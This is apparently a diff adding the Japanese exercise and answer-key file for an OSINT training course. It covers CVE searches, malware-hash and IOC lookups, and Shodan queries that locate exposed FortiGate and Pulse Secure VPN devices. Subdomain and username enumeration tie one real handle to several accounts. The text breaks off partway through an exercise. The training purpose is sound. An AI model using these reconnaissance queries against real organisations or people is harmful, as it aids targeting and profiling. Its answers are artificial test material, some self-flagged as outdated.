@@ -1,0 +1,1298 @@
+# OSINT トレーニング 実践講座（02_osint_advanced.pptx）設問データ
+# 表示スライドの演習のみ収録（333 以降の非表示スライド・KeePass の操作練習は対象外）。
+# volatile: true の設問は、外部サービスの値が時期で変わるため講座前に答えを確認すること。
+course: osint-advanced
+title: OSINT実践
+order: 30
+version: 2026-12
+description: |
+  OSINT ツール（Google 検索、VirusTotal、OTX、Shodan、crt.sh、Triage、subfinder など）の使い方を、チャレンジ問題と実調査に近いハンズオンで身につける講座です。
+exercises:
+
+  # =========================== 3.1 基本ツール：Google ===========================
+  - id: ch1-1
+    kind: challenge
+    title: チャレンジ1-1：Google 検索（脆弱性情報）
+    chapter: "3.1"
+    slide_anchor: チャレンジ 1-1 - Google 検索
+    minutes: 10
+    mode: form
+    context: |
+      以下の調査内容について、Google 検索を用いて解答してください。
+      [調査対象]
+      CVE-2025-53770（Microsoft SharePoint Server、通称 ToolShell）の公開情報を調査し、以下を確認してください。
+      ※ PoC はページの閲覧のみとし、ダウンロード・実行はしないでください（PoC を装ったマルウェアも存在します）
+    note: |
+      検索例："CVE-2025-53770" site:jvndb.jvn.jp ／ site:msrc.microsoft.com ／ site:cisa.gov ／ site:github.com before:2025-07-31
+      学習ポイント：Pwn2Own（2025年5月）→ 7月の月例パッチ（CVE-2025-49704/49706）→ 修正の回避による悪用開始（7/18）→ Microsoft の公表（7/19）→ KEV 追加（7/20）→ PoC 公開（7/21頃）の時系列を並べ、対応に使える時間を考える。
+      修正済みでも回避されて新たな CVE になることがある。公的機関の注意喚起がなくても JVN iPedia 等で国内向け情報を確認できる。
+    questions:
+      - id: q1
+        type: short
+        prompt: JVN iPedia に登録された識別番号（JVNDB-）
+        answer: JVNDB-2025-009668
+        auto_grade: true
+      - id: q2
+        type: long
+        prompt: CVSS スコアと影響を受ける製品の範囲
+        answer: 9.8（Critical、Microsoft 評価）／オンプレミスの SharePoint Server（Subscription Edition、2019、2016）
+        auto_grade: false
+        explanation: Microsoft 365 の SharePoint Online は影響なし
+      - id: q3
+        type: short
+        prompt: CISA の KEV カタログに追加された日付
+        answer: 2025年7月20日
+        accept: [2025/07/20, 2025/7/20, 2025-07-20, 2025年07月20日]
+        auto_grade: true
+      - id: q4
+        type: short
+        prompt: GitHub で最初に PoC が公開された時期
+        answer: 2025年7月21日頃（Microsoft の修正公開直後）
+        auto_grade: false
+        volatile: true
+        explanation: 講座前に GitHub の公開日を確認する
+
+  - id: ch1-2
+    kind: challenge
+    title: チャレンジ1-2：Google 検索（統計資料）
+    chapter: "3.1"
+    slide_anchor: チャレンジ 1-2 - Google 検索
+    minutes: 10
+    mode: form
+    context: |
+      以下の調査内容について、Google 検索を用いて解答してください。
+      [調査対象]
+      警察庁「令和8年上半期におけるサイバー空間をめぐる脅威の情勢等について」の一次資料（PDF）を発見し、以下を確認してください。
+    note: |
+      検索例：site:npa.go.jp filetype:pdf "脅威の情勢" 令和8年
+      学習ポイント：ニュース記事の数字ではなく、発表元の一次資料で数値を確認する。年次版（令和7年）と上半期版を取り違えないよう注意。
+    questions:
+      - id: q1
+        type: short
+        prompt: 資料が掲載されている警察庁 Web サイトの URL
+        answer: https://www.npa.go.jp/publications/statistics/cybersecurity/data/R8kami/R08_kami_cyber_jousei.pdf
+        auto_grade: false
+        volatile: true
+        explanation: PDF の URL は講座前に確認する
+      - id: q2
+        type: short
+        prompt: 令和8年上半期のランサムウェア被害の報告件数
+        answer: 123件
+        accept: ["123"]
+        auto_grade: true
+      - id: q3
+        type: short
+        prompt: ランサムウェアの感染経路で最も多いものとその割合
+        answer: VPN 機器：18件（感染経路の有効回答36件中、50%）
+        auto_grade: false
+
+  - id: ch1-3
+    kind: challenge
+    title: チャレンジ1-3：Google 画像検索
+    chapter: "3.1"
+    slide_anchor: チャレンジ 1-3 - Google 画像検索
+    minutes: 10
+    mode: form
+    context: |
+      以下の画像を元に、指定の情報を確認してください。
+      [調査対象]
+      ログイン画面の画像から製品を特定し、関連する脆弱性を確認してください。（画像はスライドを参照）
+    note: |
+      画像は自社の検証環境やベンダー公式ドキュメントの画面を使い、実在組織のログイン画面は使わない。使用前に Google レンズで狙った結果が出るか確認する。
+      調査の流れ：Google レンズでロゴからベンダー（Fortinet）を特定 → 検索結果を読み比べて製品（FortiGate）と機能（SSL-VPN）を特定 → "FortiOS" "SSL-VPN" site:cisa.gov などで KEV を確認。
+      チャレンジ1-2 の「感染経路の最多は VPN 機器」とつながる。
+    questions:
+      - id: q1
+        type: short
+        prompt: 製品名と、何のログイン画面か
+        answer: Fortinet FortiGate（FortiOS）の SSL-VPN ログイン画面
+        auto_grade: false
+        explanation: ロゴだけではベンダーまでしか分からない点がポイント
+      - id: q2
+        type: short
+        prompt: 悪用が確認されている脆弱性（CISA KEV 登録済み）を1件
+        answer: 例：CVE-2024-21762（FortiOS SSL-VPN の境界外書き込み、2024年2月に KEV 登録）
+        auto_grade: false
+        explanation: CVE-2018-13379（SSL-VPN のパストラバーサルによる認証情報漏えい）など、KEV 登録済みであれば正解
+
+  # =========================== 3.1 基本ツール：VirusTotal ===========================
+  - id: ch2-1
+    kind: challenge
+    title: チャレンジ2-1：VirusTotal（ハッシュ値）
+    chapter: "3.1"
+    slide_anchor: チャレンジ2-1 - VirusTotal
+    minutes: 10
+    mode: form
+    context: |
+      以下のハッシュ値を検索して、指定する情報を確認してください。
+      [調査対象]
+      ba1fd6dd130d91182f9d0eb9e0c542b0982b87b4213bed08d0ccbd7827074f5c
+    questions:
+      - id: q1
+        type: short
+        prompt: 検知件数（全体）
+        answer: 18/56
+        auto_grade: false
+        volatile: true
+      - id: q2
+        type: short
+        prompt: TrendMicro 社の検知結果
+        answer: Trojan.JS.URSNIF.SMMR2
+        auto_grade: false
+        volatile: true
+      - id: q3
+        type: short
+        prompt: ファイルの初回登録日
+        answer: 2019-04-23 11:50:40 UTC
+        auto_grade: false
+      - id: q4
+        type: short
+        prompt: ファイルサイズ
+        answer: 58.92 KB（60338 bytes）
+        auto_grade: false
+      - id: q5
+        type: short
+        prompt: 登録時のファイル名
+        answer: 2.js
+        auto_grade: true
+      - id: q6
+        type: short
+        prompt: ファイルのダウンロード先 URL
+        answer: hxxp://news-medias[.]ru/report.exe
+        auto_grade: false
+
+  - id: ch2-2
+    kind: challenge
+    title: チャレンジ2-2：VirusTotal（ハッシュ値）
+    chapter: "3.1"
+    slide_anchor: チャレンジ2-2 - VirusTotal
+    minutes: 7
+    mode: form
+    context: |
+      以下のハッシュ値を検索して、指定する情報を確認してください。
+      [調査対象]
+      84a469121b3178ce52b18421e26efe685eac3b04c7306dfed433ed496c155c6d
+    questions:
+      - id: q1
+        type: short
+        prompt: ファイルタイプ（形式）
+        answer: Win32 EXE
+        auto_grade: false
+      - id: q2
+        type: short
+        prompt: コンパイルタイム
+        answer: 2017-11-30 23:09:28 UTC
+        auto_grade: false
+      - id: q3
+        type: short
+        prompt: 登録時のファイル名
+        answer: TempSKg43.exe
+        auto_grade: true
+      - id: q4
+        type: short
+        prompt: 実行時に作成されるファイル名
+        answer: C:\Documents and Settings\Administrator\Application Data\Microsoft\Apph0_36\aaclr_35.exe
+        auto_grade: false
+
+  - id: ch2-3
+    kind: challenge
+    title: チャレンジ2-3：VirusTotal（ハッシュ値）
+    chapter: "3.1"
+    slide_anchor: チャレンジ2-3 - VirusTotal
+    minutes: 10
+    mode: form
+    context: |
+      以下のハッシュ値を検索して、指定する情報を確認してください。
+      [調査対象]
+      790d82dbc8879020d03baca37bfb81476bedbbdcdf4edc99b5193b02e241ee2a
+    questions:
+      - id: q1
+        type: short
+        prompt: ファイルタイプ（形式）
+        answer: MS Excel Spreadsheet
+        auto_grade: false
+      - id: q2
+        type: short
+        prompt: 登録時のファイル名
+        answer: Report.xls
+        auto_grade: true
+      - id: q3
+        type: short
+        prompt: ファイル作成日
+        answer: 2015-06-05 18:17:20 UTC
+        auto_grade: false
+      - id: q4
+        type: short
+        prompt: ファイルダウンロード先の URL
+        answer: hxxp://actividades.laforetlanguages[.]com/wp-admin/BlkdOKDXL/
+        auto_grade: false
+      - id: q5
+        type: short
+        prompt: ファイルダウンロード先の HTTP レスポンスコード
+        answer: 403（動的解析では 200）
+        auto_grade: false
+        volatile: true
+      - id: q6
+        type: long
+        prompt: 作成されたファイル（スクリプトファイル）
+        answer: c:\programdata\jledshf.bat ／ c:\programdata\wetidjks.vbs
+        auto_grade: false
+        explanation: 動的解析の結果で確認する
+
+  - id: ch2-4
+    kind: challenge
+    title: チャレンジ2-4：VirusTotal（ドメイン）
+    chapter: "3.1"
+    slide_anchor: チャレンジ2-4 - VirusTotal
+    minutes: 10
+    mode: form
+    context: |
+      以下のドメインを検索して、指定する情報を確認してください。
+      [調査対象]
+      naaakkk.wikaba[.]com
+    questions:
+      - id: q1
+        type: short
+        prompt: 割当てられていた IP アドレス
+        answer: 108.160.132[.]108
+        auto_grade: false
+        volatile: true
+      - id: q2
+        type: short
+        prompt: ドメインのレジストラ
+        answer: PDR Ltd. d/b/a PublicDomainRegistry.com
+        auto_grade: false
+        volatile: true
+      - id: q3
+        type: short
+        prompt: 「1.」の IP アドレスの割当先組織
+        answer: AS-CHOOPA（Choopa：Web ホスティングサービス）
+        auto_grade: false
+        volatile: true
+      - id: q4
+        type: long
+        prompt: 「1.」の IP アドレスが過去割り当てられていたドメイン
+        answer: |
+          naaakkk.wikaba[.]com（2022-05-18）、hmnwdcgvafot[.]xyz（2021-04-02）、sigmobitecsci[.]website（2020-03-04）、www.sigmobitecsci[.]website（2020-03-03）、zhaojifang[.]top（2020-02-04）
+        auto_grade: false
+        volatile: true
+
+  # =========================== 3.1 基本ツール：OTX ===========================
+  - id: ch3-1
+    kind: challenge
+    title: チャレンジ3-1：OTX
+    chapter: "3.1"
+    slide_anchor: チャレンジ3-1 - OTX
+    minutes: 10
+    mode: form
+    context: |
+      以下のドメインを検索して、指定する情報を確認してください。
+      [調査対象]
+      web.casacam[.]net
+    questions:
+      - id: q1
+        type: short
+        prompt: ドメインに割り当てられていた IP アドレス
+        answer: 162.210.102[.]230
+        auto_grade: false
+        volatile: true
+      - id: q2
+        type: short
+        prompt: IP アドレスの割り当て地域
+        answer: United States
+        auto_grade: false
+        volatile: true
+      - id: q3
+        type: short
+        prompt: ドメインの登録レジストラ
+        answer: TLDS, LLC DBA SRSPLUS
+        auto_grade: false
+        volatile: true
+      - id: q4
+        type: long
+        prompt: ドメインを管理する DNS サーバ
+        answer: NS1.DYNU.COM 〜 NS6.DYNU.COM
+        auto_grade: false
+        volatile: true
+      - id: q5
+        type: long
+        prompt: ドメインの性質（Google 検索も使用）
+        answer: ダイナミック DNS サービスに紐づけられるドメインである
+        auto_grade: false
+
+  - id: ch3-2
+    kind: challenge
+    title: チャレンジ3-2：OTX
+    chapter: "3.1"
+    slide_anchor: チャレンジ3-2 - OTX
+    minutes: 10
+    mode: form
+    context: |
+      以下のドメインを検索して、指定する情報を確認してください。
+      [調査対象]
+      tftpupdate.ftpserver[.]biz
+    questions:
+      - id: q1
+        type: short
+        prompt: ドメインに割り当てられていた IP アドレス
+        answer: 108.61.163[.]36
+        auto_grade: false
+        volatile: true
+      - id: q2
+        type: short
+        prompt: IP アドレスの割り当て地域
+        answer: Japan
+        auto_grade: false
+        volatile: true
+      - id: q3
+        type: short
+        prompt: ドメインの登録レジストラ
+        answer: RETHEM HOSTING LLC
+        auto_grade: false
+        volatile: true
+      - id: q4
+        type: long
+        prompt: ドメインを管理する DNS サーバ
+        answer: NS1.CHANGEIP.COM 〜 NS5.CHANGEIP.COM
+        auto_grade: false
+        volatile: true
+      - id: q5
+        type: short
+        prompt: 関連する攻撃者グループ
+        answer: BlackTech
+        auto_grade: false
+        volatile: true
+        explanation: Pulse の情報から確認する
+
+  # =========================== 3.1 基本ツール：DNS History ===========================
+  - id: ch4-1
+    kind: challenge
+    title: チャレンジ4-1：DNS History
+    chapter: "3.1"
+    slide_anchor: チャレンジ4-1 – DNS History
+    minutes: 10
+    mode: form
+    context: |
+      以下のドメインを検索して、指定する情報を確認してください。
+      [調査対象]
+      docomokouza[.]jp
+      ※ 検索時は [] を削除してください
+      [関連情報]
+      ドコモ口座ドメイン名流出の背景　企業・政府におけるドメイン運用の課題
+      https://www.watch.impress.co.jp/docs/series/suzukij/1534421.html
+    note: 関連事例：2024年7月のドロップキャッチ事案（lightup-nara.jp、sapjp[.]com）
+    questions:
+      - id: q1
+        type: long
+        prompt: 割り当てられていた IP アドレスの変遷を確認してください
+        answer: |
+          2021-05-11 → 2021-11-14 211.14.74.204
+          2021-12-13 → 2023-07-28 211.14.74.250
+          2023-09-01 → 2023-09-01 150.95.255.38
+          2023-09-06 → 2023-09-22 157.7.94.93
+        auto_grade: false
+        volatile: true
+      - id: q2
+        type: long
+        prompt: 本ドメインを管理する DNS サーバの変遷を確認してください
+        answer: |
+          2021-05-11 → 2023-05-23 ns1/ns2.dcmp.jp
+          2023-05-28 → 2023-07-28 *.akam.net（Akamai）
+          2023-09-01 → 2023-09-01 dns1/dns2.onamae.com
+          2023-09-06 → 2023-09-22 01〜04.dnsv.jp
+        auto_grade: false
+        volatile: true
+      - id: q3
+        type: long
+        prompt: ドメインの所有者が変更された時期の確認とその根拠を解答してください
+        answer: 2023/09/01 頃。割り当てられていた IP アドレスが、ドコモ保有（211.14.64.0/20）から GMO 保有（150.95.255.38）に変わり、DNS サーバも *.akam.net から *.onamae.com に移っている
+        auto_grade: false
+
+  # =========================== 3.1 基本ツール：Shodan ===========================
+  - id: ch5-1
+    kind: challenge
+    title: チャレンジ5-1：Shodan（IP アドレス）
+    chapter: "3.1"
+    slide_anchor: チャレンジ5-1 - Shodan
+    minutes: 7
+    mode: form
+    context: |
+      以下の IP アドレスを検索して、指定する情報を確認してください。
+      [調査対象]
+      150.66.6.78
+    note: 解答 md・PDF は旧調査対象（203.145.233[.]234／61.195.99[.]210）の値。スライドの調査対象 150.66.6.78 の値は講座前に確認して記入する
+    questions:
+      - id: q1
+        type: short
+        prompt: 稼働するサービスおよびポート番号
+        answer: 講座前に確認して記入
+        auto_grade: false
+        volatile: true
+        explanation: 旧調査対象の例：135/TCP、445/TCP、3389/TCP（RDP）、5985/TCP
+      - id: q2
+        type: short
+        prompt: Windows Server のバージョンおよびエディション
+        answer: 講座前に確認して記入
+        auto_grade: false
+        volatile: true
+        explanation: 旧調査対象の例：Windows Server 2012 R2
+      - id: q3
+        type: short
+        prompt: コンピュータ名
+        answer: 講座前に確認して記入
+        auto_grade: false
+        volatile: true
+        explanation: 旧調査対象の例：WIN-8071DNL45PI（RDP のスクリーンショット・NTLM 情報から確認）
+      - id: q4
+        type: short
+        prompt: ログイン画面のユーザ名
+        answer: 講座前に確認して記入
+        auto_grade: false
+        volatile: true
+        explanation: 旧調査対象の例：Administrator
+
+  - id: ch5-2
+    kind: challenge
+    title: チャレンジ5-2：Shodan（IP アドレス）
+    chapter: "3.1"
+    slide_anchor: チャレンジ5-2 - Shodan
+    minutes: 7
+    mode: form
+    context: |
+      以下の IP アドレスを検索して、指定する情報を確認してください。
+      [調査対象]
+      103.75.70.51
+    note: 解答 md・PDF は旧調査対象（35.78.83[.]237／103.140.136[.]16）の値。スライドの調査対象 103.75.70.51 の値は講座前に確認して記入する
+    questions:
+      - id: q1
+        type: short
+        prompt: 稼働するサービスおよびポート番号
+        answer: 講座前に確認して記入
+        auto_grade: false
+        volatile: true
+        explanation: 旧調査対象の例：22/TCP、80/TCP
+      - id: q2
+        type: short
+        prompt: OpenSSH のバージョン
+        answer: 講座前に確認して記入
+        auto_grade: false
+        volatile: true
+        explanation: 旧調査対象の例：SSH-2.0-OpenSSH_8.7
+      - id: q3
+        type: short
+        prompt: 脆弱性情報の一番古い年度の CVE 番号
+        answer: 講座前に確認して記入
+        auto_grade: false
+        volatile: true
+        explanation: 旧調査対象の例：CVE-2007-2768
+
+  - id: ch5-3
+    kind: challenge
+    title: チャレンジ5-3：Shodan（favicon ハッシュ）
+    chapter: "3.1"
+    slide_anchor: チャレンジ5-3 - Shodan
+    minutes: 7
+    mode: form
+    context: |
+      以下の情報を検索して、指定する情報を確認してください。
+      [調査対象]
+      http.favicon.hash:945408572
+    questions:
+      - id: q1
+        type: short
+        prompt: トータルカウントの確認（全体）
+        answer: 171,563件（2025/11/26 時点）
+        auto_grade: false
+        volatile: true
+      - id: q2
+        type: short
+        prompt: トータルカウントの確認（日本のみ）
+        answer: 6,724件（2025/11/26 時点）
+        auto_grade: false
+        volatile: true
+      - id: q3
+        type: short
+        prompt: TOP PRODUCTS で一番多い機種名の確認
+        answer: Fortinet FortiGate-30E（2025/11/26 時点）
+        auto_grade: false
+        volatile: true
+      - id: q4
+        type: short
+        prompt: 「3.」の機種のシリアル番号（検索結果の一番上の結果から確認）
+        answer: 例：88.117.232.178 の場合 FGT30E5619056973
+        auto_grade: false
+        volatile: true
+        explanation: 検索結果の並びは変わるため、受講者が見た IP アドレスとの組で確認する
+
+  - id: ch5-4
+    kind: challenge
+    title: チャレンジ5-4：Shodan（HTML 検索）
+    chapter: "3.1"
+    slide_anchor: チャレンジ5-4 - Shodan
+    minutes: 7
+    mode: form
+    context: |
+      以下の情報を検索して、指定する情報を確認してください。
+      [調査対象]
+      http.html:"welcome.cgi?p=logo"
+    questions:
+      - id: q1
+        type: short
+        prompt: トータルカウントの確認（全体）
+        answer: 15,993件（2025/11/26 時点）
+        auto_grade: false
+        volatile: true
+      - id: q2
+        type: short
+        prompt: トータルカウントの確認（日本のみ）
+        answer: 1,676件（2025/11/26 時点）
+        auto_grade: false
+        volatile: true
+      - id: q3
+        type: short
+        prompt: TOP PRODUCTS で一番多い製品名の確認
+        answer: Pulse Secure（Ivanti Connect Secure／Pulse Connect Secure）
+        auto_grade: false
+        volatile: true
+      - id: q4
+        type: short
+        prompt: 製品の favicon ハッシュを確認
+        answer: "-1439222863"
+        auto_grade: false
+        volatile: true
+
+  # =========================== 3.2 目的別ツール ===========================
+  - id: ch6-1
+    kind: challenge
+    title: チャレンジ6-1：DNSdumpster
+    chapter: "3.2"
+    slide_anchor: チャレンジ6-1 - DNSdumpster
+    minutes: 10
+    mode: form
+    context: |
+      以下のドメインを検索して、以下の内容を確認してください。
+      [調査対象]
+      armoris.co.jp
+    note: armoris.co.jp の DNS は Cloudflare に移行済み（2026-12 時点で NS は *.ns.cloudflare.com）。解答 md の「GMO-DNS」は移行前の値
+    questions:
+      - id: q1
+        type: short
+        prompt: 権威 DNS サーバを運用する組織を確認してください
+        answer: CLOUDFLARENET（Cloudflare）
+        auto_grade: false
+        volatile: true
+      - id: q2
+        type: short
+        prompt: メールサーバを運用する組織を確認してください
+        answer: MICROSOFT-CORP-MSN-AS-BLOCK
+        auto_grade: false
+        volatile: true
+      - id: q3
+        type: long
+        prompt: ホストで稼働するサービスのバージョンを確認してください
+        answer: SSH-2.0-OpenSSH_7.6p1 Ubuntu-4ubuntu0.5 ／ SSH-2.0-OpenSSH_7.6p1 Ubuntu-4ubuntu0.6
+        auto_grade: false
+        volatile: true
+      - id: q4
+        type: short
+        prompt: 153.127.48.250 の稼働ポートを確認してください
+        answer: 22/TCP、80/TCP、443/TCP
+        auto_grade: false
+        volatile: true
+
+  - id: ch6-2
+    kind: challenge
+    title: チャレンジ6-2：crt.sh
+    chapter: "3.2"
+    slide_anchor: チャレンジ6-2 - crt.sh
+    minutes: 10
+    mode: form
+    context: |
+      以下のドメインを検索して、以下の内容を確認してください。
+      [調査対象]
+      armoris.co[.]jp
+      URL：https://crt.sh/?q=%.armoris.co.jp&output=json
+    note: q3・q4 の時刻は解答 md と解答 PDF で 04:32:14 と 05:32:14 が入れ替わっている。講座前に crt.sh で確認する（証明書の開始日時は CT ログ登録より前に設定されることが多い）
+    questions:
+      - id: q1
+        type: short
+        prompt: 証明書が発行されているドメインの件数を確認してください
+        answer: 9件（www、goat、challenge、m-handson、canvas、chat、remote、dashboard、api）
+        auto_grade: false
+        volatile: true
+      - id: q2
+        type: short
+        prompt: ホスト「www」の発行者（Issuer）を確認してください
+        answer: C=US, O=Google Trust Services LLC, CN=GTS CA 1D4
+        auto_grade: false
+        volatile: true
+      - id: q3
+        type: short
+        prompt: ホスト「chat」に最初に発行された証明書の発行日時を確認してください
+        answer: Sep 18 04:32:14 2020 GMT（解答 md では 05:32:14、講座前に確認）
+        auto_grade: false
+        volatile: true
+      - id: q4
+        type: short
+        prompt: 「3.」がログサーバに登録されたタイミングを確認してください
+        answer: 2020-09-18 05:32:14 UTC（解答 md では 04:32:14、講座前に確認）
+        auto_grade: false
+        volatile: true
+
+  - id: ch6-3
+    kind: challenge
+    title: チャレンジ6-3：Whoxy
+    chapter: "3.2"
+    slide_anchor: チャレンジ6-3 - Whoxy
+    minutes: 10
+    mode: form
+    context: |
+      以下のドメインを検索して、以下の内容を確認してください。
+      [調査対象]
+      centosupdates[.]com
+      ※ 検索時は [] を削除してください
+    questions:
+      - id: q1
+        type: short
+        prompt: ドメインの登録日を確認してください
+        answer: 2023年9月7日（7th September 2023）
+        auto_grade: false
+        volatile: true
+      - id: q2
+        type: short
+        prompt: ドメインの権威 DNS サーバを確認してください（2021年03月時点）
+        answer: ns03.domaincontrol.com、ns04.domaincontrol.com
+        auto_grade: false
+      - id: q3
+        type: short
+        prompt: ドメインの権威 DNS サーバを確認してください（2023年06月時点）
+        answer: ns1.bodis.com、ns2.bodis.com、ns3.bd-verify-gu7sqsxf6r.com
+        auto_grade: false
+      - id: q4
+        type: long
+        prompt: 2022年11月17日時点の Whois データとその前の Whois データの差分を確認してください
+        answer: "Email: centosupdates.com[@]domainsbyproxy.com がない"
+        auto_grade: false
+
+  - id: ch6-4
+    kind: challenge
+    title: チャレンジ6-4：WhatsMyName
+    chapter: "3.2"
+    slide_anchor: チャレンジ6-4 - WhatsMyName
+    minutes: 10
+    mode: form
+    context: |
+      以下の調査対象を用いて、指定する情報を確認してください。
+      [調査対象]
+      hirox246
+    questions:
+      - id: q1
+        type: short
+        prompt: 同一ユーザ名で登録されたサービスの件数を確認してください
+        answer: 13件
+        auto_grade: false
+        volatile: true
+        explanation: Ameblo、BIGO Live、Blogspot、Bluesky、archive.org、lolprofile、Mastodon、Scratch、Telegram、TikTok、Twitter（アーカイブ）、YouTube など
+      - id: q2
+        type: long
+        prompt: 各アカウントのうち共通項目を確認してください（ユーザ名以外）
+        answer: アイコン画像に共通の画像が使用されているアカウントは同一ユーザのアカウントであると考えられる
+        auto_grade: false
+        volatile: true
+        explanation: アイコンが同じサービスの例：Clubhouse、Scratch、Streamlabs、Twitter、twpro.jp
+
+  - id: ch6-5-1
+    kind: challenge
+    title: チャレンジ6-5：Triage（1）
+    chapter: "3.2"
+    slide_anchor: チャレンジ6-5 – Triage (1)
+    minutes: 10
+    mode: form
+    context: |
+      対象ファイルを検索し、以下の内容に解答してください。
+      [調査対象]
+      2230d95e2845a41330677fab95fa6af4（MD5）
+      https://tria.ge/230411-vctf6afd4w
+    questions:
+      - id: q1
+        type: short
+        prompt: マルウェアの種別（ファミリー名）を確認してください
+        answer: CobaltStrike
+        accept: [Cobalt Strike]
+        auto_grade: true
+      - id: q2
+        type: long
+        prompt: マルウェアの通信先を確認してください
+        answer: |
+          hxxps://diggin-fzbvcfcyagemchbq.z01.azurefd[.]net/restore/how/3RG4G5T87
+          hxxps://diggin-fzbvcfcyagemchbq.z01.azurefd[.]net/pages/404.html
+        auto_grade: false
+      - id: q3
+        type: long
+        prompt: ファミリー名のツールについて調査してください
+        answer: 有償のペネトレーションテストに使用するツール
+        auto_grade: false
+
+  - id: ch6-5-2
+    kind: challenge
+    title: チャレンジ6-5：Triage（2）
+    chapter: "3.2"
+    slide_anchor: チャレンジ6-5 – Triage (2)
+    minutes: 10
+    mode: form
+    context: |
+      対象ファイルを検索し、以下の内容に解答してください。
+      [調査対象]
+      23e2134379d01a6efcfb519df2819bce（MD5）
+      https://tria.ge/230520-vn5zbsgc7w
+    questions:
+      - id: q1
+        type: short
+        prompt: マルウェアの種別（ファミリー名）を確認してください
+        answer: LockBit
+        auto_grade: true
+      - id: q2
+        type: long
+        prompt: マルウェアの通信先 IP アドレスおよび割当先を確認してください
+        answer: |
+          95.101.143[.]155:443（Akamai Technologies）
+          52.152.110[.]14:443（Microsoft Corporation）
+          20.42.73[.]27:443（Microsoft Corporation）
+          173.223.113[.]164:443（Akamai Technologies）
+          173.223.113[.]131:80（Akamai Technologies）
+          204.79.197[.]203:80（Microsoft Corporation）
+          93.184.221[.]240:80（EDGECAST）
+        auto_grade: false
+      - id: q3
+        type: long
+        prompt: 「2.」の通信先 IP アドレスで不審な通信先があるか確認してください
+        answer: Microsoft、Akamai、EDGECAST（CDN サービス）のため、IP アドレスからは不審な通信先かの判断は難しい
+        auto_grade: false
+      - id: q4
+        type: short
+        prompt: NOTEPAD.exe で実行した脅迫のテキストのパスを確認してください
+        answer: C:\n23qtiHmE.README.txt
+        auto_grade: true
+
+  - id: ch6-6
+    kind: challenge
+    title: チャレンジ6-6：ATT&CK
+    chapter: "3.2"
+    slide_anchor: チャレンジ6-6 – ATT&CK
+    minutes: 10
+    mode: form
+    context: |
+      以下の攻撃者グループについて、調査してください。
+      [調査対象]
+      APT41
+    questions:
+      - id: q1
+        type: short
+        prompt: 本攻撃者グループの情報の作成日を確認してください
+        answer: 2019年9月23日（23 September 2019）
+        auto_grade: false
+      - id: q2
+        type: short
+        prompt: 本攻撃者グループの別名を確認してください
+        answer: Wicked Panda
+        auto_grade: false
+        volatile: true
+        explanation: ATT&CK の Associated Groups に複数の別名が載る。CrowdStrike の命名である Wicked Panda を想定
+      - id: q3
+        type: short
+        prompt: 「2.」の名前を付けたセキュリティベンダを特定してください
+        answer: CrowdStrike
+        auto_grade: false
+      - id: q4
+        type: short
+        prompt: 本攻撃者グループによる攻撃を最後に確認した（情報を公開した）セキュリティベンダを確認してください
+        answer: Mandiant（参考文献 4）
+        auto_grade: false
+        volatile: true
+      - id: q5
+        type: short
+        prompt: 「4.」の攻撃はどこの組織をターゲットにしていたか確認してください
+        answer: 米国の州政府（U.S. State Government）
+        auto_grade: false
+        volatile: true
+
+  - id: ch6-7
+    kind: challenge
+    title: チャレンジ6-7：urlscan.io
+    chapter: "3.2"
+    slide_anchor: チャレンジ6-7 - urlscan.io
+    minutes: 10
+    mode: form
+    context: |
+      以下のドメインについて、最も古いスキャン結果を基に調査してください。
+      [調査対象]
+      t4uwm.tik-tok-18[.]com
+      ※ 検索時は [] を削除してください
+    note: |
+      解答 md・PDF は旧調査対象（mufgyd[.]com）の値。スライドの解答欄も「実施前に確認・記入」のまま。
+      参考：https://urlscan.io/result/01a175d8-fc48-7608-b8c9-678048c36642/ 、https://crt.sh/json?cn=tik-tok-18.com
+      外部サービスの値は変化するため、確認時のスクリーンショットを予備として保存する
+    questions:
+      - id: q1
+        type: short
+        prompt: 騙られていたサービスについて確認してください
+        answer: 講座前に確認して記入
+        auto_grade: false
+        volatile: true
+      - id: q2
+        type: short
+        prompt: 割り当てられていた IP アドレスについて確認してください
+        answer: 講座前に確認して記入
+        auto_grade: false
+        volatile: true
+      - id: q3
+        type: short
+        prompt: SSL 証明書の発行日付について確認してください
+        answer: 講座前に確認して記入
+        auto_grade: false
+        volatile: true
+
+  # =========================== 3.4 コマンドラインツール ===========================
+  - id: ch7-1
+    kind: challenge
+    title: チャレンジ7-1：subfinder
+    chapter: "3.4"
+    slide_anchor: チャレンジ7-1 - subfinder
+    minutes: 10
+    mode: form
+    context: |
+      以下のドメインを調査してください。
+      [調査対象]
+      adamas[.]work
+      ※ 調査時は [] を削除してください
+    questions:
+      - id: q1
+        type: short
+        prompt: 取得できたサブドメインの件数を確認してください
+        answer: 10件（2025/12/01 時点）
+        auto_grade: false
+        volatile: true
+        explanation: subfinder -d adamas.work
+      - id: q2
+        type: short
+        prompt: IP アドレスが取得できたドメインの件数を確認してください
+        answer: 5件（2025/12/01 時点）
+        auto_grade: false
+        volatile: true
+        explanation: subfinder -d adamas.work -active -ip
+
+  - id: ch7-2
+    kind: challenge
+    title: チャレンジ7-2：subfinder
+    chapter: "3.4"
+    slide_anchor: チャレンジ7-2 - subfinder
+    minutes: 10
+    mode: form
+    context: |
+      以下のドメインを調査してください。
+      [調査対象]
+      当日、共有します
+    note: 調査対象は iseto.co.jp（スライドのノートより）。解答は 2024/07/09 時点の値で古いため講座前に確認する
+    questions:
+      - id: q1
+        type: short
+        prompt: 取得できたサブドメインの件数を確認してください
+        answer: 30件（2024/07/09 時点）
+        auto_grade: false
+        volatile: true
+      - id: q2
+        type: short
+        prompt: IP アドレスが取得できたドメインの件数を確認してください
+        answer: 25件（2024/07/09 時点）
+        auto_grade: false
+        volatile: true
+
+  - id: ch8-1
+    kind: challenge
+    title: チャレンジ8-1：Blackbird
+    chapter: "3.4"
+    slide_anchor: チャレンジ8-1 - Blackbird
+    minutes: 10
+    mode: form
+    context: |
+      以下のユーザ名を調査してください。
+      [調査対象]
+      hirox246
+      $ python blackbird.py --username hirox246 --csv
+    questions:
+      - id: q1
+        type: short
+        prompt: 表示されたサイト数を解答してください
+        answer: 16（2025/12/01 時点）
+        auto_grade: false
+        volatile: true
+      - id: q2
+        type: long
+        prompt: 同一ユーザのアカウントを特定してください
+        answer: |
+          5件（2025/12/01 時点）
+          https://bsky.app/profile/hirox246.bsky.social
+          https://scratch.mit.edu/users/hirox246/
+          https://www.clubhouse.com/@hirox246
+          https://x.com/hirox246
+          https://t.me/hirox246
+        auto_grade: false
+        volatile: true
+        explanation: アイコン画像などの共通点から同一ユーザと判断する（チャレンジ6-4 と同じ考え方）
+
+  - id: ch8-2
+    kind: challenge
+    title: チャレンジ8-2：Blackbird
+    chapter: "3.4"
